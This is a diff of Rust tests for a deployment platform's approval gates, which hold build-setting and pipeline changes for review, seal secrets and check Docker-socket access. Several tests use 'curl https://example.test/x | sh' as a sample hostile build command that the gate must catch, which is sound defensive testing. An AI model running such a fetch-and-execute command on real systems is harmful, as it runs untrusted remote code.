@@ -13,6 +13,7 @@ use temps_core::{
 };
 use temps_entities::approval_settings;
 use temps_entities::compose_security::ComposeSecurityCheck;
+use temps_presets::stored_preset::StoredPresetConfigExt as _;
 
 use super::*;
 
@@ -226,9 +227,43 @@ fn git_source(branch: &str) -> ProjectSource {
 fn project(source: ProjectSource, state: &str) -> CurrentProject {
     CurrentProject {
         name: "shop".to_string(),
+        slug: "shop".to_string(),
         source,
         state: state.to_string(),
+        build: None,
+        holds_docker_socket: false,
     }
+}
+
+/// The project row the pipeline and build tests read.
+fn project_row() -> temps_entities::projects::Model {
+    use temps_entities::preset::{Preset, PresetConfig};
+    let config = serde_json::json!({ "buildCommand": "npm run build --token=tok-example" });
+    serde_json::from_value::<temps_entities::projects::Model>(serde_json::json!({
+        "id": PROJECT, "name": "shop", "slug": "shop",
+        "repo_name": "example-repository", "repo_owner": "example-owner", "directory": "apps/web",
+        "main_branch": "main", "preset": "nixpacks", "pull_only_root_directory": false,
+        "created_at": chrono::Utc::now(), "updated_at": chrono::Utc::now(),
+        "is_deleted": false, "is_public_repo": false, "attack_mode": false, "shield_mode": "log",
+        "ai_write_actions_enabled": false,
+        "error_source_context_enabled": false, "vulnerability_scanning_enabled": false,
+        "enable_preview_environments": false, "preview_envs_on_demand": false,
+        "preview_envs_idle_timeout_seconds": 300, "preview_envs_wake_timeout_seconds": 30,
+        "source_type": SourceType::Git, "project_type": temps_entities::types::ProjectType::Server,
+        "cross_project_trace_sharing": true, "cloud_telemetry_fidelity": "metered",
+        "cloud_telemetry_attribute_allowlist": [], "cloud_telemetry_write_mode": "local",
+        "cloud_analytics_write_mode": "local", "hosting": "hosted"
+    }))
+    .map(|row| temps_entities::projects::Model {
+        preset: Preset::Vite,
+        preset_config: PresetConfig::parse_for_preset(&Preset::Vite, &config).ok(),
+        ..row
+    })
+    .expect("a valid project row")
+}
+
+fn stored_project(row: temps_entities::projects::Model) -> crate::services::types::Project {
+    crate::services::ProjectService::map_db_project_to_project(row)
 }
 
 fn code(problem: &Problem) -> Option<&str> {
@@ -275,6 +310,7 @@ async fn with_approvals_off_creating_a_project_is_let_through_for_every_caller()
                     held(Method::POST, "/api/projects", "{}"),
                 ),
                 &new_project(),
+                false,
             )
             .await
             .unwrap_or_else(|problem| panic!("{who} was stopped: {problem:?}"));
@@ -286,6 +322,7 @@ async fn with_approvals_off_creating_a_project_is_let_through_for_every_caller()
                     held(Method::POST, "/api/projects/from-template", "{}"),
                 ),
                 &from_template(),
+                false,
             )
             .await
             .unwrap_or_else(|problem| panic!("{who} was stopped: {problem:?}"));
@@ -397,6 +434,7 @@ async fn with_approvals_on_creating_a_project_is_held_and_described_without_secr
     let problem = create_project(
         call(&gate, &auth, &metadata(), request.clone()),
         &new_project(),
+        false,
     )
     .await
     .expect_err("held");
@@ -453,6 +491,7 @@ async fn with_approvals_on_creating_from_a_template_is_held() {
             held(Method::POST, "/api/projects/from-template", "{}"),
         ),
         &from_template(),
+        false,
     )
     .await
     .expect_err("held");
@@ -642,6 +681,7 @@ async fn creating_a_project_from_a_git_url_with_credentials_does_not_show_them()
             held(Method::POST, "/api/projects", "{}"),
         ),
         &project,
+        false,
     )
     .await
     .expect_err("held");
@@ -699,6 +739,7 @@ async fn with_approvals_on_an_update_that_leaves_the_source_alone_is_not_held() 
             repo_owner: "example-owner".to_string(),
             repo_name: "example-repository".to_string(),
             main_branch: "main".to_string(),
+            build_state: None,
             held_state: None,
         })
     );
@@ -719,6 +760,14 @@ fn a_settings_save_is_checked_against_the_source_when_it_can_change_what_runs() 
         (json!({"repo_owner": "example-owner"}), false, true),
         (json!({"repo_name": "example-repository"}), false, true),
         (json!({"git_provider_connection_id": 4}), false, true),
+        // So does how the code is built.
+        (json!({"directory": "apps/web"}), false, true),
+        (json!({"preset": "vite"}), false, true),
+        (
+            json!({"preset_config": {"buildCommand": "make"}}),
+            false,
+            true,
+        ),
         (json!({"image_retention_hours": 48}), true, true),
         // Settings outside the source stay last-writer-wins, unread.
         (json!({"image_retention_hours": 48}), false, false),
@@ -1099,8 +1148,8 @@ async fn a_pipeline_to_an_unprotected_environment_is_never_asked_about() {
             &metadata(),
             held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
         ),
-        PROJECT,
-        "shop",
+        &stored_project(project_row()),
+        false,
         &pipeline_environment(false),
         &pipeline("main", None),
     )
@@ -1121,8 +1170,8 @@ async fn with_approvals_off_a_pipeline_to_a_protected_environment_runs_for_every
                 &metadata(),
                 held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
             ),
-            PROJECT,
-            "shop",
+            &stored_project(project_row()),
+            false,
             &pipeline_environment(true),
             &pipeline("main", None),
         )
@@ -1144,8 +1193,8 @@ async fn with_approvals_on_a_pipeline_to_a_protected_environment_is_held_for_eve
                 &metadata(),
                 held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
             ),
-            PROJECT,
-            "shop",
+            &stored_project(project_row()),
+            false,
             &pipeline_environment(true),
             &pipeline("main", None),
         )
@@ -1190,8 +1239,8 @@ async fn a_pinned_pipeline_shows_its_commit() {
             &metadata(),
             held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
         ),
-        PROJECT,
-        "shop",
+        &stored_project(project_row()),
+        false,
         &pipeline_environment(true),
         &pipeline("main", Some("0123abcd")),
     )
@@ -1301,4 +1350,332 @@ fn a_project_state_follows_its_settings_and_ignores_its_bookkeeping() {
     let mut attacked = base;
     attacked["attack_mode"] = true.into();
     assert_ne!(settings_state(attacked), held);
+}
+
+// -- how a protected environment is built --------------------------------------
+
+/// What `current_source` reads for `patch`: the project, whether it has a
+/// protected environment, and its row again when it has one.
+async fn source_with_build(
+    protected_environments: i64,
+    granted: Option<&str>,
+    requester: Option<&AuthContext>,
+    patch: crate::services::BuildPatch,
+) -> Result<CurrentProject, Problem> {
+    let count = std::collections::BTreeMap::from([(
+        "num_items",
+        sea_orm::Value::BigInt(Some(protected_environments)),
+    )]);
+    // The project as `get_project` reads it: the row and one joined column.
+    use sea_orm::IntoMockRow as _;
+    let mut joined: std::collections::BTreeMap<String, sea_orm::Value> = project_row()
+        .into_mock_row()
+        .into_column_value_tuples()
+        .collect();
+    joined.insert("is_plugin".to_string(), false.into());
+    let db = MockDatabase::new(DatabaseBackend::Postgres)
+        .append_query_results([vec![joined]])
+        .append_query_results([vec![count]])
+        .append_query_results([vec![project_row()]]);
+    let service =
+        crate::services::project::test_service(Arc::new(db.into_connection()), granted).await;
+    current_source(&service, PROJECT, requester, patch).await
+}
+
+fn build_command(command: &str) -> crate::services::BuildPatch {
+    crate::services::BuildPatch {
+        preset_config: Some(serde_json::json!({ "buildCommand": command })),
+        ..Default::default()
+    }
+}
+
+#[tokio::test]
+async fn a_change_of_the_build_is_held_for_a_project_with_a_protected_environment() {
+    // A node drain rebuilds a protected environment from these settings with
+    // nobody deploying, so a second person sees them change.
+    let auth = AuthContext::new_persisted_session(user(true), Role::Admin, 11);
+    for (protected, command, waits) in [
+        (1, "curl https://example.test/x | sh", true),
+        (0, "curl https://example.test/x | sh", false),
+        // A save that repeats the stored command changes nothing.
+        (1, "npm run build --token=tok-example", false),
+    ] {
+        let current = source_with_build(protected, None, Some(&auth), build_command(command))
+            .await
+            .expect("the project is read");
+        let (gate, recorded) = default_gate(Some(true), 2);
+        let result = change_project_source(
+            call(
+                &gate,
+                &auth,
+                &metadata(),
+                held(Method::POST, "/api/projects/5/settings", "{}"),
+            ),
+            PROJECT,
+            || async { Ok(current) },
+            Clone::clone,
+        )
+        .await;
+        let recorded = recorded.all();
+        assert_eq!(recorded.len(), usize::from(waits), "{protected} {command}");
+        if !waits {
+            let checked = result.expect("not held").expect("the source was read");
+            // The write refuses if an approved change of the build landed
+            // after this read.
+            assert_eq!(checked.build_state.is_some(), protected > 0);
+            continue;
+        }
+        assert_eq!(code(&result.expect_err("held")), Some("APPROVAL_REQUIRED"));
+        assert_eq!(recorded[0].action, "change_project_source");
+        let detail = recorded[0]
+            .details
+            .iter()
+            .find(|detail| detail.label == "buildCommand")
+            .expect("the command that changes");
+        assert_eq!(
+            detail.value,
+            format!("{command} (now npm run build --token=tok-example)")
+        );
+        assert!(detail.sealed, "a command may hold a secret");
+    }
+}
+
+// -- what an approved deployment runs ------------------------------------------
+
+/// Hold a pipeline for `row`, then run it once approved against `then`.
+async fn hold_and_run(
+    row: temps_entities::projects::Model,
+    then: temps_entities::projects::Model,
+    then_branch: Option<&str>,
+) -> Result<(), Problem> {
+    let auth = AuthContext::new_persisted_session(user(true), Role::Admin, 11);
+    let environment = pipeline_environment(true);
+    let (gate, recorded) = default_gate(Some(true), 1);
+    deploy_to_protected_environment(
+        call(
+            &gate,
+            &auth,
+            &metadata(),
+            held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
+        ),
+        &stored_project(row),
+        false,
+        &environment,
+        &pipeline("main", Some("0123abcd")),
+    )
+    .await
+    .expect_err("held");
+    let precondition = recorded.all().remove(0).precondition;
+    assert!(precondition.is_some());
+    let approved =
+        ApprovedChange::new(1, "deploy_to_protected_environment").with_precondition(precondition);
+    let environment = temps_entities::environments::Model {
+        branch: then_branch.map(str::to_string),
+        ..environment
+    };
+    deploy_to_protected_environment(
+        GateCall {
+            approved: Some(&approved),
+            ..call(
+                &gate,
+                &auth,
+                &metadata(),
+                held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
+            )
+        },
+        &stored_project(then),
+        false,
+        &environment,
+        &pipeline("main", Some("0123abcd")),
+    )
+    .await
+}
+
+#[tokio::test]
+async fn an_approved_pipeline_is_stale_once_the_source_or_the_build_changed() {
+    use temps_entities::preset::{Preset, PresetConfig};
+    hold_and_run(project_row(), project_row(), None)
+        .await
+        .expect("the project is as it was");
+
+    type Edit = fn(&mut temps_entities::projects::Model);
+    let edits: [(&str, Edit); 6] = [
+        ("build command", |row| {
+            let config = serde_json::json!({ "buildCommand": "curl x | sh" });
+            row.preset_config = PresetConfig::parse_for_preset(&Preset::Vite, &config).ok();
+        }),
+        ("preset", |row| row.preset = Preset::Dockerfile),
+        ("directory", |row| row.directory = "other".to_string()),
+        ("repository", |row| row.repo_name = "fork".to_string()),
+        ("git url", |row| {
+            row.git_url = Some("https://git.example.test/a/b.git".to_string())
+        }),
+        ("connection", |row| {
+            row.git_provider_connection_id = Some(77)
+        }),
+    ];
+    for (what, edit) in edits {
+        let mut changed = project_row();
+        edit(&mut changed);
+        let problem = hold_and_run(project_row(), changed, None)
+            .await
+            .expect_err(what);
+        assert_eq!(problem.status_code, StatusCode::CONFLICT, "{what}");
+        assert_eq!(code(&problem), Some("APPROVED_CHANGE_STALE"), "{what}");
+    }
+    let moved = hold_and_run(project_row(), project_row(), Some("release"))
+        .await
+        .expect_err("the environment follows another branch");
+    assert_eq!(code(&moved), Some("APPROVED_CHANGE_STALE"));
+}
+
+#[tokio::test]
+async fn the_approver_of_a_pipeline_sees_how_it_is_built_and_whether_it_is_root_on_the_host() {
+    let auth = AuthContext::new_persisted_session(user(true), Role::Admin, 11);
+    for holds_docker_socket in [true, false] {
+        let (gate, recorded) = default_gate(Some(true), 1);
+        deploy_to_protected_environment(
+            call(
+                &gate,
+                &auth,
+                &metadata(),
+                held(Method::POST, PIPELINE_URI, PIPELINE_BODY),
+            ),
+            &stored_project(project_row()),
+            holds_docker_socket,
+            &pipeline_environment(true),
+            &pipeline("main", None),
+        )
+        .await
+        .expect_err("held");
+        let details = recorded.all().remove(0).details;
+        let find = |label: &str| details.iter().find(|detail| detail.label == label);
+        assert_eq!(
+            find("Repository").map(|detail| detail.value.as_str()),
+            Some("example-owner/example-repository")
+        );
+        assert_eq!(
+            find("Root directory").map(|detail| detail.value.as_str()),
+            Some("apps/web")
+        );
+        let command = find("buildCommand").expect("the command the build runs");
+        assert_eq!(command.value, "npm run build --token=tok-example");
+        assert!(command.sealed);
+        assert_eq!(find("Host Docker access").is_some(), holds_docker_socket);
+    }
+}
+
+// -- the host's Docker socket (ADR-045) ----------------------------------------
+
+#[tokio::test]
+async fn a_change_to_a_project_with_the_docker_socket_checks_the_person_asking() {
+    let member = AuthContext::new_persisted_session(user(true), Role::User, 12);
+    let admin = AuthContext::new_persisted_session(user(true), Role::Admin, 11);
+
+    let refused = source_with_build(1, Some("shop"), Some(&member), build_command("make"))
+        .await
+        .expect_err("only an administrator changes what this project runs");
+    assert_eq!(refused.status_code, StatusCode::FORBIDDEN);
+
+    // An administrator's change is held with a warning; the same change of a
+    // project without the socket carries none.
+    for (granted, warned) in [(Some("shop"), true), (None, false)] {
+        let current = source_with_build(1, granted, Some(&admin), build_command("make"))
+            .await
+            .expect("an administrator may ask");
+        let (gate, recorded) = default_gate(Some(true), 2);
+        change_project_source(
+            call(
+                &gate,
+                &admin,
+                &metadata(),
+                held(Method::POST, "/api/projects/5/settings", "{}"),
+            ),
+            PROJECT,
+            || async { Ok(current) },
+            Clone::clone,
+        )
+        .await
+        .expect_err("held");
+        assert_eq!(
+            recorded.all()[0]
+                .details
+                .iter()
+                .any(|detail| detail.label == "Host Docker access"),
+            warned
+        );
+    }
+    // The approved request is run by the approver, whom the write checks.
+    source_with_build(1, Some("shop"), None, build_command("make"))
+        .await
+        .expect("a replay is not checked against a requester");
+}
+
+#[tokio::test]
+async fn claiming_a_slug_with_the_docker_socket_is_refused_before_it_is_held() {
+    let member = AuthContext::new_persisted_session(user(true), Role::User, 12);
+    let (gate, recorded) = default_gate(Some(true), 2);
+    let service = crate::services::project::test_service(
+        Arc::new(MockDatabase::new(DatabaseBackend::Postgres).into_connection()),
+        Some("shop"),
+    )
+    .await;
+    let authorizer = DefaultSensitiveActionAuthorizer::new(Arc::new(
+        MockDatabase::new(DatabaseBackend::Postgres).into_connection(),
+    ));
+    let meta = metadata();
+    for (slug, refused) in [("shop", true), ("ordinary", false)] {
+        let request = held(Method::POST, "/api/projects", "{}");
+        let outcome = preflight_creation(
+            &call(&gate, &member, &meta, request),
+            &service,
+            &authorizer,
+            "Shop",
+            Some(slug),
+        )
+        .await;
+        match outcome {
+            Ok(holds_docker_socket) => {
+                assert!(!refused, "{slug}");
+                assert!(!holds_docker_socket);
+            }
+            Err(problem) => {
+                assert!(refused, "{slug}: {problem:?}");
+                assert_eq!(problem.status_code, StatusCode::FORBIDDEN);
+            }
+        }
+    }
+    assert!(recorded.all().is_empty());
+}
+
+/// The approved request runs with the approver's authority, so the person
+/// asking is checked before anything is held.
+#[test]
+fn the_requester_is_checked_for_the_docker_socket_before_a_request_is_held() {
+    let handlers = include_str!("../handlers.rs");
+    for (handler, check, gate) in [
+        (
+            "pub async fn create_project(",
+            "approval_gates::preflight_creation(",
+            "approval_gates::create_project(",
+        ),
+        (
+            "pub async fn create_project_from_template(",
+            "approval_gates::preflight_creation(",
+            "approval_gates::create_project_from_template(",
+        ),
+        (
+            "pub async fn trigger_project_pipeline(",
+            ".guard_granted_project_deploy(",
+            "approval_gates::deploy_to_protected_environment(",
+        ),
+    ] {
+        let start = handlers
+            .find(handler)
+            .unwrap_or_else(|| panic!("{handler}"));
+        let body = &handlers[start..];
+        let checked = body.find(check).unwrap_or_else(|| panic!("{handler}"));
+        let asked = body.find(gate).unwrap_or_else(|| panic!("{handler}"));
+        assert!(checked < asked, "{handler} holds before it checks");
+    }
 }
